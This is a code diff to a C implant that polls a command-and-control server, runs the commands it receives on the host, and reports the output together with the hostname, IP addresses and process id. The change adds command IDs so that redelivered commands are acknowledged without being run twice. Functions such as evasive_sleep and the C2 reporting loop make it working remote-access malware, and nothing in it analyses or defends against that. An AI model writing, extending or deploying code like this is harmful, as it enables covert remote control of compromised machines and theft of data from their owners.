@@ -59,7 +59,8 @@ static void evasive_sleep(int seconds)
     sleep(seconds);
 }
 
-static void report_result(const bsb_config_t *cfg, const char *command, const char *output)
+static void report_result(const bsb_config_t *cfg, const char *command, const char *output,
+                             const char *cmd_id)
 {
     char hostname[256];
     gethostname(hostname, sizeof(hostname) - 1);
@@ -74,6 +75,7 @@ static void report_result(const bsb_config_t *cfg, const char *command, const ch
     cJSON_AddStringToObject(root, "output", output);
     cJSON_AddStringToObject(root, "client", cfg->c2.client_id);
     cJSON_AddStringToObject(root, "command", command);
+    cJSON_AddStringToObject(root, "cmd_id", cmd_id ? cmd_id : "");
     cJSON_AddNumberToObject(root, "pid", (double)getpid());
     cJSON_AddStringToObject(root, "hostname", hostname);
     cJSON_AddStringToObject(root, "ips", ips);
@@ -269,10 +271,23 @@ int main(void)
 
         bsb_backoff_reset(&backoff);
 
-        char *output = execute_command(&cfg, plaintext);
-        report_result(&cfg, plaintext, output);
-
-        free(output);
+        char *cmd_id = NULL;
+        char *command = bsb_command_unwrap(plaintext, &cmd_id);
+        if (bsb_command_id_seen(cmd_id))
+        {
+            /* Redelivery of a command this process already ran: report it
+             * so the C2 acks it, but never execute it twice. */
+            report_result(&cfg, command, "(duplicate delivery ignored)", cmd_id);
+        }
+        else
+        {
+            bsb_command_id_remember(cmd_id);
+            char *output = execute_command(&cfg, command);
+            report_result(&cfg, command, output, cmd_id);
+            free(output);
+        }
+        free(command);
+        free(cmd_id);
         free(plaintext);
 
         evasive_sleep(bsb_config_sleep_seconds(&cfg));
